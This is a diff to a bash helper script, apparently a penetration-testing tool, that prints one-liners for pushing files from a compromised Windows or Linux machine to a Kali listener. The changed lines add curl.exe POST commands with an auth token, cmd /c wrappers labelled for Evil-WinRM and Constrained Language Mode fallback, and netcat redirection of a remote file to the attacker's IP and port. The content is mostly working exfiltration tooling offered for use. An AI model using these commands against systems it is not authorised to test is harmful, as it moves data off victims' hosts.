@@ -303,7 +303,9 @@ else
       ps_cmd="try{\$wc=New-Object Net.WebClient;\$wc.Headers.Add('X-Auth-Token',$ps_token);\$b=[IO.File]::ReadAllBytes($ps_filepath);[Text.Encoding]::ASCII.GetString(\$wc.UploadData($ps_push_url,'POST',\$b))}catch{\$_.Exception.Message}"
       option 'PowerShell (Net.WebClient UploadData)' "$ps_cmd"
       option 'CMD only (cmd.exe — do NOT run inside PowerShell)' "powershell -NoP -Command $(cmd_quote "$ps_cmd")"
-      option 'Windows curl.exe (CLM fallback)' "curl.exe -fsS -X POST -H $(cmd_quote "X-Auth-Token: $auth_token") --data-binary @$(cmd_quote "$remote_filepath") $(cmd_quote "$push_url")"
+      curl_push_cmd="curl.exe -fsS -X POST -H $(cmd_quote "X-Auth-Token: $auth_token") --data-binary @$(cmd_quote "$remote_filepath") $(cmd_quote "$push_url")"
+      option 'Windows curl.exe (CLM fallback)' "$curl_push_cmd"
+      option 'Windows curl.exe via cmd /c (Evil-WinRM / PS> safe)' "cmd /c $(ps_quote "$curl_push_cmd")"
     else
       option 'curl (Raw POST)' "curl -fsS -X POST -H $(sh_quote "X-Auth-Token: $auth_token") --data-binary @${q_filepath} $(sh_quote "$push_url")"
       option 'wget (Raw POST)' "wget -qO- --header=$(sh_quote "X-Auth-Token: $auth_token") --post-file=${q_filepath} $(sh_quote "$push_url")"
@@ -377,7 +379,9 @@ except KeyboardInterrupt:
 
     printf '\nRun on the REMOTE machine (sends the file to Kali):\n'
     if [[ "$remote_os" == windows ]]; then
-      option 'Netcat (Windows)' ".\nc64.exe $server_ip $port < $(cmd_quote "$remote_filepath")"
+      nc_push_cmd=".\\nc64.exe $server_ip $port < $(cmd_quote "$remote_filepath")"
+      option 'Netcat (PowerShell; via cmd /c redirection)' "cmd /c $(ps_quote "$nc_push_cmd")"
+      option 'Netcat (CMD)' "$nc_push_cmd"
     else
       option 'Netcat (Linux)' "nc $(sh_quote "$server_ip") $port < $q_filepath"
     fi
